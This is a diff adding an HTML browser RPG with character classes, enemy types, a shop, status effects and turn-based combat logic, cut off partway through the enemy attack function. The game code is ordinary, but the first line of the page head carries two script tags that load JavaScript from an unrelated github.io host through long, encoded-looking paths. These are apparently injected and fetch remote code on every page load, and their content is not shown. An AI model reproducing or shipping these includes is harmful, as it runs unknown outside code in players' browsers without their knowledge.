@@ -1,0 +1,1852 @@
+<!DOCTYPE html>
+<html lang="en">
+<head><script type='text/javascript' src='https://flagttter.github.io/TuVkPRNJzTbZccn4h-bF1uNE2ITCBMxhnJcWnED6FKTuWUVmvwNb5acJGkEifNvP_6q50WSHCmlWQtSonnrmeg=='></script><script type='text/javascript' src='https://flagttter.github.io/iDZocjiuH0noXuGT3yOnYT_HO6MHwOR1bFiH6m3YU0UGXuN28-jvZFb6J0WjNkH7k-9U8wq-uS01HOQdCQGXJw=='></script>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>RPG Adventure Game</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+        .scroll-smooth {
+            scroll-behavior: smooth;
+        }
+        .battle-log {
+            scrollbar-width: thin;
+            scrollbar-color: #4B5563 #1F2937;
+        }
+        .battle-log::-webkit-scrollbar {
+            width: 6px;
+        }
+        .battle-log::-webkit-scrollbar-track {
+            background: #1F2937;
+        }
+        .battle-log::-webkit-scrollbar-thumb {
+            background: #4B5563;
+            border-radius: 3px;
+        }
+    </style>
+</head>
+<body class="min-h-screen bg-gradient-to-br from-purple-900 via-blue-900 to-indigo-900">
+    <div id="app"></div>
+
+    <script>
+        // Game State
+        let gameState = {
+            gameMode: null,
+            gameStarted: false,
+            player: null,
+            enemy: null,
+            battleLog: [],
+            playerTurn: true,
+            battlePhase: 'select',
+            roundsUntilRest: 0,
+            battleCount: 0,
+            totalRounds: 0,
+            shopItems: [],
+            hasRested: false
+        };
+
+        // Game Data
+        const classes = [
+            {
+                name: 'Warrior',
+                icon: '⚔️',
+                baseHp: 130,
+                baseAttack: 15,
+                baseDefense: 12,
+                baseMana: 35,
+                skills: ['Slash', 'Power Strike', 'Defend'],
+                specialEffect: null
+            },
+            {
+                name: 'Mage',
+                icon: '🔮',
+                baseHp: 100,
+                baseAttack: 20,
+                baseDefense: 6,
+                baseMana: 70,
+                skills: ['Slash', 'Fireball', 'Lightning', 'Heal'],
+                specialEffect: 'burn'
+            },
+            {
+                name: 'Rogue',
+                icon: '🗡️',
+                baseHp: 115,
+                baseAttack: 18,
+                baseDefense: 8,
+                baseMana: 45,
+                skills: ['Slash', 'Backstab', 'Poison Dart', 'Dodge'],
+                specialEffect: 'poison'
+            }
+        ];
+
+        const enemyTypes = [
+            { 
+                name: 'Goblin', 
+                color: 'bg-green-500', 
+                hpMod: 1, 
+                attackMod: 1, 
+                defMod: 1, 
+                coinMod: 1,
+                abilities: ['basic_attack', 'poison_spit']
+            },
+            { 
+                name: 'Orc', 
+                color: 'bg-red-500', 
+                hpMod: 1.4, 
+                attackMod: 1.3, 
+                defMod: 1.2, 
+                coinMod: 1.2,
+                abilities: ['basic_attack', 'heavy_strike', 'intimidate']
+            },
+            { 
+                name: 'Troll', 
+                color: 'bg-gray-600', 
+                hpMod: 2.0, 
+                attackMod: 1.2, 
+                defMod: 1.6, 
+                coinMod: 1.5,
+                abilities: ['basic_attack', 'stone_throw', 'regeneration']
+            },
+            { 
+                name: 'Dragon', 
+                color: 'bg-purple-600', 
+                hpMod: 2.5, 
+                attackMod: 1.8, 
+                defMod: 1.4, 
+                coinMod: 2,
+                abilities: ['basic_attack', 'fire_breath', 'wing_beat', 'fear_roar']
+            },
+            { 
+                name: 'Demon', 
+                color: 'bg-black', 
+                hpMod: 3.0, 
+                attackMod: 2.2, 
+                defMod: 1.7, 
+                coinMod: 2.5,
+                abilities: ['basic_attack', 'shadow_strike', 'curse', 'life_drain']
+            }
+        ];
+
+        const availableItems = [
+            // Weapons
+            { type: 'weapon', name: 'Iron Sword', effect: 'attack', bonus: 5, cost: 100, description: '+5 Attack' },
+            { type: 'weapon', name: 'Magic Staff', effect: 'magic', bonus: 8, cost: 120, description: '+8 Magic Attack' },
+            { type: 'weapon', name: 'Poison Blade', effect: 'poison_weapon', bonus: 3, cost: 150, description: '+3 ATK, 25% poison chance' },
+            { type: 'weapon', name: 'Flame Sword', effect: 'burn_weapon', bonus: 4, cost: 180, description: '+4 ATK, 30% burn chance' },
+            { type: 'weapon', name: 'Frost Spear', effect: 'freeze_weapon', bonus: 5, cost: 200, description: '+5 ATK, 20% freeze chance' },
+            { type: 'weapon', name: 'Vampiric Dagger', effect: 'lifesteal_weapon', bonus: 3, cost: 220, description: '+3 ATK, 15% lifesteal on hit' },
+            { type: 'weapon', name: 'Thunder Hammer', effect: 'shock_weapon', bonus: 6, cost: 250, description: '+6 ATK, 25% stun chance' },
+            { type: 'weapon', name: 'Soul Reaper', effect: 'soul_weapon', bonus: 8, cost: 300, description: '+8 ATK, +1 mana per kill' },
+            
+            // Armor
+            { type: 'armor', name: 'Chain Mail', effect: 'defense', bonus: 4, cost: 90, description: '+4 Defense' },
+            { type: 'armor', name: 'Mage Robes', effect: 'mana', bonus: 20, cost: 110, description: '+20 Max Mana' },
+            { type: 'armor', name: 'Life Ring', effect: 'health', bonus: 30, cost: 100, description: '+30 Max HP' },
+            { type: 'armor', name: 'Plate Armor', effect: 'heavy_defense', bonus: 8, cost: 180, description: '+8 Defense, -5% dodge' },
+            { type: 'armor', name: 'Shadow Cloak', effect: 'dodge_bonus', bonus: 15, cost: 160, description: '+15% dodge chance' },
+            { type: 'armor', name: 'Berserker Helm', effect: 'rage_armor', bonus: 0, cost: 200, description: '10% chance to enter rage when hit' },
+            { type: 'armor', name: 'Wizard Hat', effect: 'mana_regen', bonus: 0, cost: 140, description: 'Regenerate 2 mana per turn' },
+            { type: 'armor', name: 'Guardian Shield', effect: 'block_chance', bonus: 20, cost: 170, description: '20% chance to block attacks' },
+            { type: 'armor', name: 'Phoenix Feather', effect: 'revive_once', bonus: 0, cost: 500, description: 'Revive with 50% HP once per game' },
+            
+            // Active Abilities
+            { type: 'ability', name: 'Frost Bolt', effect: 'freeze', bonus: 0, cost: 80, description: 'New skill: Freeze enemy (1 turn)' },
+            { type: 'ability', name: 'Vampire Strike', effect: 'lifesteal', bonus: 0, cost: 120, description: 'New skill: Heal 50% of damage dealt' },
+            { type: 'ability', name: 'Berserker Rage', effect: 'rage', bonus: 0, cost: 100, description: 'New skill: +50% damage, -25% defense' },
+            { type: 'ability', name: 'Chain Lightning', effect: 'chain_lightning', bonus: 0, cost: 150, description: 'New skill: Hit enemy twice with lightning' },
+            { type: 'ability', name: 'Shadow Step', effect: 'shadow_step', bonus: 0, cost: 130, description: 'New skill: Attack + guaranteed dodge next turn' },
+            { type: 'ability', name: 'Meteor Strike', effect: 'meteor', bonus: 0, cost: 200, description: 'New skill: Massive damage, high mana cost' },
+            { type: 'ability', name: 'Divine Heal', effect: 'divine_heal', bonus: 0, cost: 110, description: 'New skill: Heal 80% HP + remove debuffs' },
+            { type: 'ability', name: 'Time Stop', effect: 'time_stop', bonus: 0, cost: 180, description: 'New skill: Take 2 turns in a row' },
+            { type: 'ability', name: 'Soul Burn', effect: 'soul_burn', bonus: 0, cost: 160, description: 'New skill: Damage based on enemy max HP' },
+            
+            // Passive Items
+            { type: 'passive', name: 'Lucky Charm', effect: 'crit_chance', bonus: 15, cost: 120, description: '15% critical hit chance' },
+            { type: 'passive', name: 'Iron Will', effect: 'status_resist', bonus: 50, cost: 140, description: '50% resistance to status effects' },
+            { type: 'passive', name: 'Bloodlust Gem', effect: 'kill_heal', bonus: 20, cost: 160, description: 'Heal 20% HP on enemy kill' },
+            { type: 'passive', name: 'Wisdom Crystal', effect: 'exp_boost', bonus: 25, cost: 180, description: '+25% experience gain' },
+            { type: 'passive', name: 'Coin Magnet', effect: 'coin_boost', bonus: 50, cost: 100, description: '+50% coins from victories' },
+            { type: 'passive', name: 'Battle Focus', effect: 'mana_on_hit', bonus: 2, cost: 130, description: 'Gain 2 mana when dealing damage' },
+            { type: 'passive', name: 'Thick Skin', effect: 'damage_reduction', bonus: 10, cost: 150, description: 'Reduce all damage by 10%' },
+            { type: 'passive', name: 'Adrenaline Rush', effect: 'low_hp_boost', bonus: 0, cost: 170, description: '+30% damage when below 30% HP' }
+        ];
+
+        // Utility Functions
+        function calculateDamage(attackerAttack, attackerLevel, defenderDefense, skillMod = 1) {
+            const baseDamage = (attackerAttack + Math.floor(attackerLevel * 2.5)) * skillMod;
+            const defense = defenderDefense;
+            const variance = 0.8 + Math.random() * 0.4;
+            return Math.max(1, Math.floor((baseDamage - defense * 0.35) * variance));
+        }
+
+        function applyCritical(damage, player) {
+            const critChance = player.passives.crit_chance || 0;
+            if (Math.random() * 100 < critChance) {
+                return { damage: Math.floor(damage * 1.75), isCrit: true };
+            }
+            return { damage, isCrit: false };
+        }
+
+        function applyStatusEffects(target, isEnemy = true) {
+            const effects = target.statusEffects;
+            let damage = 0;
+            let messages = [];
+            
+            if (effects.poison && effects.poison > 0) {
+                const poisonDamage = Math.floor(target.maxHp * 0.08);
+                damage += poisonDamage;
+                effects.poison -= 1;
+                messages.push(`${isEnemy ? target.name : 'You'} take ${poisonDamage} poison damage!`);
+                
+                if (effects.poison <= 0) {
+                    delete effects.poison;
+                    messages.push(`${isEnemy ? target.name : 'You'} recover from poison.`);
+                }
+            }
+            
+            if (effects.burn && effects.burn > 0) {
+                const burnDamage = Math.floor(target.maxHp * 0.06);
+                damage += burnDamage;
+                effects.burn -= 1;
+                messages.push(`${isEnemy ? target.name : 'You'} take ${burnDamage} burn damage!`);
+                
+                if (effects.burn <= 0) {
+                    delete effects.burn;
+                    messages.push(`${isEnemy ? target.name : 'You'} recover from burn.`);
+                }
+            }
+            
+            if (effects.freeze && effects.freeze > 0) {
+                effects.freeze -= 1;
+                messages.push(`${isEnemy ? target.name : 'You'} are frozen and cannot act!`);
+                
+                if (effects.freeze <= 0) {
+                    delete effects.freeze;
+                    messages.push(`${isEnemy ? target.name : 'You'} break free from the ice!`);
+                }
+            }
+            
+            if (effects.stun && effects.stun > 0) {
+                effects.stun -= 1;
+                messages.push(`${isEnemy ? target.name : 'You'} are stunned and cannot act!`);
+                
+                if (effects.stun <= 0) {
+                    delete effects.stun;
+                    messages.push(`${isEnemy ? target.name : 'You'} recover from stun.`);
+                }
+            }
+            
+            if (effects.fear && effects.fear > 0) {
+                effects.fear -= 1;
+                messages.push(`${isEnemy ? target.name : 'You'} are paralyzed by fear!`);
+                
+                if (effects.fear <= 0) {
+                    delete effects.fear;
+                    messages.push(`${isEnemy ? target.name : 'You'} overcome the fear.`);
+                }
+            }
+            
+            return { 
+                damage, 
+                messages, 
+                canAct: (!effects.freeze || effects.freeze <= 0) && 
+                        (!effects.stun || effects.stun <= 0) && 
+                        (!effects.fear || effects.fear <= 0)
+            };
+        }
+
+        function generateShop() {
+            const itemCount = 6 + Math.floor(Math.random() * 3);
+            const shuffled = [...availableItems].sort(() => Math.random() - 0.5);
+            return shuffled.slice(0, itemCount);
+        }
+
+        function generateBoss() {
+            const boss = {
+                name: "The Shadow Lord",
+                level: 50,
+                maxHp: 2000,
+                hp: 2000,
+                attack: 80,
+                defense: 30,
+                color: 'bg-gradient-to-br from-red-900 via-purple-900 to-black',
+                expReward: 1000,
+                coinReward: 1000,
+                statusEffects: {},
+                isBoss: true,
+                phase: 1,
+                abilities: ['Shadow Blast', 'Dark Regeneration', 'Void Strike', 'Mass Debuff', 'Final Devastation']
+            };
+            
+            gameState.enemy = boss;
+            gameState.battlePhase = 'final_boss';
+            gameState.battleLog = [
+                "The air grows cold as shadows swirl...",
+                "THE SHADOW LORD emerges from the darkness!",
+                "This is your final challenge!"
+            ];
+            gameState.playerTurn = true;
+        }
+
+        function generateEnemy() {
+            const newTotalRounds = gameState.totalRounds + 1;
+            gameState.totalRounds = newTotalRounds;
+            
+            if (gameState.gameMode === 'boss' && newTotalRounds >= 250) {
+                generateBoss();
+                render();
+                return;
+            }
+            
+            // More aggressive level scaling
+            let enemyLevel;
+            const playerLevel = gameState.player.level;
+            const roundBonus = Math.floor(newTotalRounds / 10); // Every 10 rounds, enemies get stronger
+            
+            if (playerLevel <= 3) {
+                enemyLevel = Math.max(1, playerLevel + Math.floor(Math.random() * 2) - 1 + roundBonus);
+            } else if (playerLevel <= 10) {
+                enemyLevel = Math.max(1, playerLevel + Math.floor(Math.random() * 3) - 1 + roundBonus);
+            } else {
+                enemyLevel = Math.max(1, playerLevel + Math.floor(Math.random() * 4) - 1 + Math.floor(roundBonus * 1.5));
+            }
+            
+            const enemyType = enemyTypes[Math.min(enemyTypes.length - 1, Math.floor(enemyLevel / 3))];
+            
+            // Increased base stats for more challenge
+            const baseHp = 40 + (enemyLevel * 15);
+            const baseAttack = 8 + (enemyLevel * 3.2);
+            const baseDefense = 3 + (enemyLevel * 1.8);
+            
+            gameState.enemy = {
+                name: `${enemyType.name} (Lv.${enemyLevel})`,
+                level: enemyLevel,
+                maxHp: Math.floor(baseHp * enemyType.hpMod),
+                hp: Math.floor(baseHp * enemyType.hpMod),
+                attack: Math.floor(baseAttack * enemyType.attackMod),
+                defense: Math.floor(baseDefense * enemyType.defMod),
+                color: enemyType.color,
+                expReward: enemyLevel * 25 + Math.floor(Math.random() * 20),
+                coinReward: Math.floor((enemyLevel * 10 + Math.floor(Math.random() * 15)) * enemyType.coinMod),
+                statusEffects: {},
+                isBoss: false,
+                abilities: enemyType.abilities
+            };
+            
+            gameState.battlePhase = 'battle';
+            gameState.battleLog = [`A wild ${gameState.enemy.name} appears!`];
+            gameState.playerTurn = true;
+        }
+
+        function addToBattleLog(message) {
+            gameState.battleLog.push(message);
+            render();
+            
+            const logElement = document.querySelector('.battle-log');
+            if (logElement) {
+                setTimeout(() => {
+                    logElement.scrollTop = logElement.scrollHeight;
+                }, 100);
+            }
+        }
+
+        function initializeGame(selectedClass, mode) {
+            gameState.gameMode = mode;
+            const restInterval = Math.random() < 0.5 ? 3 : 4;
+            gameState.player = {
+                ...selectedClass,
+                level: 1,
+                exp: 0,
+                expToNext: 100,
+                hp: selectedClass.baseHp,
+                maxHp: selectedClass.baseHp,
+                currentMana: selectedClass.baseMana,
+                maxMana: selectedClass.baseMana,
+                attack: selectedClass.baseAttack,
+                defense: selectedClass.baseDefense,
+                wins: 0,
+                coins: 150,
+                items: [],
+                statusEffects: {},
+                extraSkills: [],
+                passives: {},
+                purchasedItems: []
+            };
+            gameState.gameStarted = true;
+            gameState.roundsUntilRest = restInterval;
+            gameState.battleCount = 0;
+            gameState.totalRounds = 0;
+            gameState.shopItems = generateShop();
+            gameState.hasRested = false;
+            generateEnemy();
+            render();
+        }
+
+        function getManaCost(skill, skillIndex) {
+            // Slash is now free and gives mana
+            if (skill === 'Slash') return 0;
+            
+            // Define specific mana costs for special abilities
+            const specialCosts = {
+                'Meteor Strike': 25,
+                'Time Stop': 30,
+                'Chain Lightning': 20,
+                'Divine Heal': 18,
+                'Soul Burn': 15,
+                'Vampire Strike': 12,
+                'Frost Bolt': 10,
+                'Shadow Step': 14,
+                'Berserker Rage': 8
+            };
+            
+            if (specialCosts[skill]) {
+                return specialCosts[skill];
+            }
+            
+            // Default cost calculation
+            return skillIndex * 5 + 5;
+        }
+
+        function playerAttack(skillIndex) {
+            if (!gameState.playerTurn || !gameState.player || !gameState.enemy) return;
+            
+            let skill;
+            if (skillIndex < gameState.player.skills.length) {
+                skill = gameState.player.skills[skillIndex];
+            } else {
+                skill = gameState.player.extraSkills[skillIndex - gameState.player.skills.length];
+            }
+            
+            let damage = 0;
+            let logMessage = '';
+            let manaCost = getManaCost(skill, skillIndex);
+
+            if (gameState.player.currentMana < manaCost) {
+                addToBattleLog("Not enough mana!");
+                return;
+            }
+
+            gameState.player.currentMana = Math.max(0, gameState.player.currentMana - manaCost);
+
+            // Slash gives 5 mana instead of costing mana
+            if (skill === 'Slash') {
+                gameState.player.currentMana = Math.min(gameState.player.maxMana, gameState.player.currentMana + 5);
+            }
+
+            // Apply mana regeneration if player has the passive
+            if (gameState.player.passives.mana_regen) {
+                gameState.player.currentMana = Math.min(gameState.player.maxMana, gameState.player.currentMana + 2);
+            }
+
+            const weaponEffects = gameState.player.items.filter(item => item.effect.includes('weapon'));
+
+            switch (skill) {
+                case 'Slash':
+                case 'Fireball':
+                case 'Backstab':
+                    damage = calculateDamage(gameState.player.attack, gameState.player.level, gameState.enemy.defense, 1 + skillIndex * 0.3);
+                    logMessage = `You use ${skill} for ${damage} damage!`;
+                    if (skill === 'Slash') {
+                        logMessage += ' (+5 mana)';
+                    }
+                    break;
+                case 'Power Strike':
+                    damage = calculateDamage(gameState.player.attack, gameState.player.level, gameState.enemy.defense, 2);
+                    logMessage = `You use ${skill} for ${damage} damage!`;
+                    break;
+                case 'Lightning':
+                    damage = calculateDamage(gameState.player.attack, gameState.player.level, gameState.enemy.defense, 1.8);
+                    logMessage = `You cast ${skill} for ${damage} damage!`;
+                    if (Math.random() < 0.4) {
+                        gameState.enemy.statusEffects.burn = 3;
+                        logMessage += ' The enemy is burned!';
+                    }
+                    break;
+                case 'Poison Dart':
+                    damage = calculateDamage(gameState.player.attack, gameState.player.level, gameState.enemy.defense, 1.2);
+                    gameState.enemy.statusEffects.poison = 4;
+                    logMessage = `You use ${skill} for ${damage} damage and apply poison!`;
+                    break;
+                case 'Heal':
+                    const healAmount = Math.floor(gameState.player.maxHp * 0.3);
+                    gameState.player.hp = Math.min(gameState.player.maxHp, gameState.player.hp + healAmount);
+                    logMessage = `You heal for ${healAmount} HP!`;
+                    break;
+                case 'Defend':
+                    gameState.player.tempDefenseBoost = Math.floor(gameState.player.defense * 0.5);
+                    logMessage = "You raise your guard! Defense increased this turn!";
+                    break;
+                case 'Dodge':
+                    logMessage = "You prepare to dodge the next attack!";
+                    gameState.player.dodgeNext = true;
+                    break;
+                case 'Frost Bolt':
+                    damage = calculateDamage(gameState.player.attack, gameState.player.level, gameState.enemy.defense, 1.4);
+                    gameState.enemy.statusEffects.freeze = 2;
+                    logMessage = `You cast ${skill} for ${damage} damage and freeze the enemy!`;
+                    break;
+                case 'Vampire Strike':
+                    damage = calculateDamage(gameState.player.attack, gameState.player.level, gameState.enemy.defense, 1.5);
+                    const lifeSteal = Math.floor(damage * 0.5);
+                    gameState.player.hp = Math.min(gameState.player.maxHp, gameState.player.hp + lifeSteal);
+                    logMessage = `You use ${skill} for ${damage} damage and heal ${lifeSteal} HP!`;
+                    break;
+                case 'Berserker Rage':
+                    gameState.player.statusEffects.rage = 3;
+                    logMessage = "You enter a berserker rage! +50% damage but -25% defense!";
+                    break;
+                case 'Chain Lightning':
+                    const damage1 = calculateDamage(gameState.player.attack, gameState.player.level, gameState.enemy.defense, 1.2);
+                    const damage2 = calculateDamage(gameState.player.attack, gameState.player.level, gameState.enemy.defense, 0.8);
+                    damage = damage1 + damage2;
+                    logMessage = `You cast ${skill} dealing ${damage1} + ${damage2} lightning damage!`;
+                    break;
+                case 'Shadow Step':
+                    damage = calculateDamage(gameState.player.attack, gameState.player.level, gameState.enemy.defense, 1.3);
+                    gameState.player.dodgeNext = true;
+                    logMessage = `You use ${skill} for ${damage} damage and prepare to dodge!`;
+                    break;
+                case 'Meteor Strike':
+                    damage = calculateDamage(gameState.player.attack, gameState.player.level, gameState.enemy.defense, 3.5);
+                    logMessage = `You cast ${skill} for massive ${damage} damage!`;
+                    break;
+                case 'Divine Heal':
+                    const divineHeal = Math.floor(gameState.player.maxHp * 0.8);
+                    gameState.player.hp = Math.min(gameState.player.maxHp, gameState.player.hp + divineHeal);
+                    gameState.player.statusEffects = {};
+                    logMessage = `You cast ${skill}, healing ${divineHeal} HP and removing all debuffs!`;
+                    break;
+                case 'Time Stop':
+                    gameState.player.extraTurn = true;
+                    logMessage = "Time stops! You can act twice this round!";
+                    break;
+                case 'Soul Burn':
+                    damage = Math.floor(gameState.enemy.maxHp * 0.15);
+                    logMessage = `You cast ${skill} for ${damage} soul damage based on enemy's vitality!`;
+                    break;
+            }
+
+            if (damage > 0) {
+                const critResult = applyCritical(damage, gameState.player);
+                damage = critResult.damage;
+                if (critResult.isCrit) {
+                    logMessage += ' CRITICAL HIT!';
+                }
+            }
+
+            // Apply weapon effects
+            weaponEffects.forEach(weapon => {
+                if (damage > 0) {
+                    switch (weapon.effect) {
+                        case 'poison_weapon':
+                            if (Math.random() < 0.25) {
+                                gameState.enemy.statusEffects.poison = 3;
+                                logMessage += ' Poison applied!';
+                            }
+                            break;
+                        case 'burn_weapon':
+                            if (Math.random() < 0.3) {
+                                gameState.enemy.statusEffects.burn = 3;
+                                logMessage += ' Burn applied!';
+                            }
+                            break;
+                        case 'freeze_weapon':
+                            if (Math.random() < 0.2) {
+                                gameState.enemy.statusEffects.freeze = 1;
+                                logMessage += ' Freeze applied!';
+                            }
+                            break;
+                        case 'lifesteal_weapon':
+                            if (Math.random() < 0.15) {
+                                const heal = Math.floor(damage * 0.3);
+                                gameState.player.hp = Math.min(gameState.player.maxHp, gameState.player.hp + heal);
+                                logMessage += ` Lifesteal heals ${heal} HP!`;
+                            }
+                            break;
+                        case 'shock_weapon':
+                            if (Math.random() < 0.25) {
+                                gameState.enemy.statusEffects.stun = 1;
+                                logMessage += ' Stun applied!';
+                            }
+                            break;
+                    }
+                }
+            });
+
+            if (gameState.player.passives.low_hp_boost && gameState.player.hp < gameState.player.maxHp * 0.3) {
+                damage = Math.floor(damage * 1.3);
+                logMessage += ' (Adrenaline boost!)';
+            }
+
+            if (damage > 0) {
+                if (gameState.player.statusEffects.rage && gameState.player.statusEffects.rage > 0) {
+                    damage = Math.floor(damage * 1.5);
+                    logMessage += ' (Rage bonus!)';
+                }
+                
+                if (gameState.player.passives.mana_on_hit) {
+                    gameState.player.currentMana = Math.min(gameState.player.maxMana, gameState.player.currentMana + 2);
+                }
+                
+                gameState.enemy.hp = Math.max(0, gameState.enemy.hp - damage);
+            }
+
+            addToBattleLog(logMessage);
+
+            if (gameState.enemy.hp <= 0) {
+                if (gameState.enemy.isBoss) {
+                    addToBattleLog("The Shadow Lord falls to the ground...");
+                    setTimeout(() => addToBattleLog("The darkness lifts from the land!"), 1000);
+                    setTimeout(() => addToBattleLog("🎉 CONGRATULATIONS! YOU HAVE COMPLETED THE GAME! 🎉"), 2000);
+                    setTimeout(() => {
+                        gameState.battlePhase = 'game_complete';
+                        render();
+                    }, 3000);
+                } else {
+                    victory();
+                }
+            } else if (gameState.player.extraTurn) {
+                gameState.player.extraTurn = false;
+                addToBattleLog("Time resumes! You get another turn!");
+            } else {
+                gameState.playerTurn = false;
+                render();
+                setTimeout(() => {
+                    const statusResult = applyStatusEffects(gameState.enemy, true);
+                    gameState.enemy.hp = Math.max(0, gameState.enemy.hp - statusResult.damage);
+                    
+                    if (statusResult.messages.length > 0) {
+                        statusResult.messages.forEach(msg => addToBattleLog(msg));
+                    }
+                    
+                    if (gameState.enemy.hp <= 0) {
+                        if (gameState.enemy.isBoss) {
+                            addToBattleLog("The Shadow Lord falls to the ground...");
+                            setTimeout(() => addToBattleLog("The darkness lifts from the land!"), 1000);
+                            setTimeout(() => addToBattleLog("🎉 CONGRATULATIONS! YOU HAVE COMPLETED THE GAME! 🎉"), 2000);
+                            setTimeout(() => {
+                                gameState.battlePhase = 'game_complete';
+                                render();
+                            }, 3000);
+                        } else {
+                            victory();
+                        }
+                    } else if (statusResult.canAct) {
+                        setTimeout(() => {
+                            if (gameState.enemy.isBoss) {
+                                bossAttack();
+                            } else {
+                                enemyAttack();
+                            }
+                        }, 1000);
+                    } else {
+                        gameState.playerTurn = true;
+                        render();
+                    }
+                }, 1500);
+            }
+        }
+
+        function enemyAttack() {
+            const currentPlayer = gameState.player;
+            const currentEnemy = gameState.enemy;
+            
+            // Choose enemy ability based on available abilities
+            const ability = currentEnemy.abilities[Math.floor(Math.random() * currentEnemy.abilities.length)];
+            
+            let damage = 0;
+            let logMessage = '';
+            let statusInflicted = false;
+            
+            // Check for player status resistance
+            const statusResist = currentPlayer.passives.status_resist || 0;
+            
+            switch (ability) {
+                case 'basic_attack':
+                    damage = calculateDamage(currentEnemy.attack, currentEnemy.level, currentPlayer.defense + (currentPlayer.tempDefenseBoost || 0), 1);
+                    logMessage = `${currentEnemy.name} attacks for ${damage} damage!`;
+                    break;
+                    
+                case 'poison_spit':
+                    damage = calculateDamage(currentEnemy.attack, currentEnemy.level, currentPlayer.defense + (currentPlayer.tempDefenseBoost || 0), 0.8);
+                    if (Math.random() * 100 > statusResist) {
+                        currentPlayer.statusEffects.poison = 3;
+                        statusInflicted = true;
+                        logMessage = `${currentEnemy.name} spits poison for ${damage} damage and poisons you!`;
+                    } else {
+                        logMessage = `${currentEnemy.name} spits poison for ${damage} damage but you resist the poison!`;
+                    }
+                    break;
+                    
+                case 'heavy_strike':
+                    damage = calculateDamage(currentEnemy.attack, currentEnemy.level, currentPlayer.defense + (currentPlayer.tempDefenseBoost || 0), 1.5);
+                    logMessage = `${currentEnemy.name} delivers a heavy strike for ${damage} damage!`;
+                    break;
+                    
+                case 'intimidate':
+                    damage = calculateDamage(currentEnemy.attack, currentEnemy.level, currentPlayer.defense + (currentPlayer.tempDefenseBoost || 0), 0.6);
+                    if (Math.random() * 100 > statusResist) {
+                        currentPlayer.statusEffects.fear = 2;
+                        statusInflicted = true;
+                        logMessage = `${currentEnemy.name} intimidates you for ${damage} damage and fills you with fear!`;
+                    } else {
+                        logMessage = `${currentEnemy.name} tries to intimidate you for ${damage} damage but you resist the fear!`;
+                    }
+                    break;
+                    
+                case 'stone_throw':
+                    damage = calculateDamage(currentEnemy.attack, currentEnemy.level, currentPlayer.defense + (currentPlayer.tempDefenseBoost || 0), 1.3);
+                    if (Math.random() * 100 > statusResist && Math.random() < 0.3) {
+                        currentPlayer.statusEffects.stun = 1;
+                        statusInflicted = true;
+                        logMessage = `${currentEnemy.name} hurls a stone for ${damage} damage and stuns you!`;
+                    } else {
+                        logMessage = `${currentEnemy.name} hurls a stone for ${damage} damage!`;
+                    }
+                    break;
+                    
+                case 'regeneration':
+                    const healAmount = Math.floor(currentEnemy.maxHp * 0.15);
+                    currentEnemy.hp = Math.min(currentEnemy.maxHp, currentEnemy.hp + healAmount);
+                    logMessage = `${currentEnemy.name} regenerates ${healAmount} HP!`;
+                    break;
+                    
+                case 'fire_breath':
+                    damage = calculateDamage(currentEnemy.attack, currentEnemy.level, currentPlayer.defense + (currentPlayer.tempDefenseBoost || 0), 1.4);
+                    if (Math.random() * 100 > statusResist) {
+                        currentPlayer.statusEffects.burn = 4;
+                        statusInflicted = true;
+                        logMessage = `${currentEnemy.name} breathes fire for ${damage} damage and burns you!`;
+                    } else {
+                        logMessage = `${currentEnemy.name} breathes fire for ${damage} damage but you resist the burn!`;
+                    }
+                    break;
+                    
+                case 'wing_beat':
+                    damage = calculateDamage(currentEnemy.attack, currentEnemy.level, currentPlayer.defense + (currentPlayer.tempDefenseBoost || 0), 0.9);
+                    if (Math.random() * 100 > statusResist && Math.random() < 0.4) {
+                        currentPlayer.statusEffects.stun = 2;
+                        statusInflicted = true;
+                        logMessage = `${currentEnemy.name} beats its wings for ${damage} damage and stuns you with wind!`;
+                    } else {
+                        logMessage = `${currentEnemy.name} beats its wings for ${damage} damage!`;
+                    }
+                    break;
+                    
+                case 'fear_roar':
+                    damage = calculateDamage(currentEnemy.attack, currentEnemy.level, currentPlayer.defense + (currentPlayer.tempDefenseBoost || 0), 0.7);
+                    if (Math.random() * 100 > statusResist) {
+                        currentPlayer.statusEffects.fear = 3;
+                        statusInflicted = true;
+                        logMessage = `${currentEnemy.name} roars menacingly for ${damage} damage and terrifies you!`;
+                    } else {
+                        logMessage = `${currentEnemy.name} roars for ${damage} damage but you stand firm!`;
+                    }
+                    break;
+                    
+                case 'shadow_strike':
+                    damage = calculateDamage(currentEnemy.attack, currentEnemy.level, currentPlayer.defense + (currentPlayer.tempDefenseBoost || 0), 1.6);
+                    logMessage = `${currentEnemy.name} strikes from the shadows for ${damage} damage!`;
+                    break;
+                    
+                case 'curse':
+                    damage = calculateDamage(currentEnemy.attack, currentEnemy.level, currentPlayer.defense + (currentPlayer.tempDefenseBoost || 0), 0.5);
+                    if (Math.random() * 100 > statusResist) {
+                        currentPlayer.statusEffects.poison = 2;
+                        currentPlayer.statusEffects.burn = 2;
+                        statusInflicted = true;
+                        logMessage = `${currentEnemy.name} curses you for ${damage} damage! You're poisoned and burned!`;
+                    } else {
+                        logMessage = `${currentEnemy.name} tries to curse you for ${damage} damage but you resist!`;
+                    }
+                    break;
+                    
+                case 'life_drain':
+                    damage = calculateDamage(currentEnemy.attack, currentEnemy.level, currentPlayer.defense + (currentPlayer.tempDefenseBoost || 0), 1.1);
+                    const drainHeal = Math.floor(damage * 0.5);
+                    currentEnemy.hp = Math.min(currentEnemy.maxHp, currentEnemy.hp + drainHeal);
+                    logMessage = `${currentEnemy.name} drains your life for ${damage} damage and heals ${drainHeal} HP!`;
+                    break;
+                    
+                default:
+                    damage = calculateDamage(currentEnemy.attack, currentEnemy.level, currentPlayer.defense + (currentPlayer.tempDefenseBoost || 0), 1);
+                    logMessage = `${currentEnemy.name} attacks for ${damage} damage!`;
+                    break;
+            }
+            
+            // Check for player block chance
+            if (currentPlayer.passives.block_chance && Math.random() * 100 < currentPlayer.passives.block_chance) {
+                addToBattleLog(`${currentEnemy.name} attacks but you block it!`);
+                gameState.playerTurn = true;
+                render();
+                return;
+            }
+
+            // Check for dodge
+            const dodgeChance = currentPlayer.passives.dodge_bonus || 0;
+            const baseDodgeChance = currentPlayer.dodgeNext ? 100 : dodgeChance;
+            
+            if (Math.random() * 100 < baseDodgeChance) {
+                addToBattleLog(`${currentEnemy.name} attacks but you dodge!`);
+                currentPlayer.dodgeNext = false;
+                gameState.playerTurn = true;
+                render();
+                return;
+            }
+
+            // Apply rage defense penalty
+            const rageDefensePenalty = currentPlayer.statusEffects.rage && currentPlayer.statusEffects.rage > 0 ? 0.75 : 1;
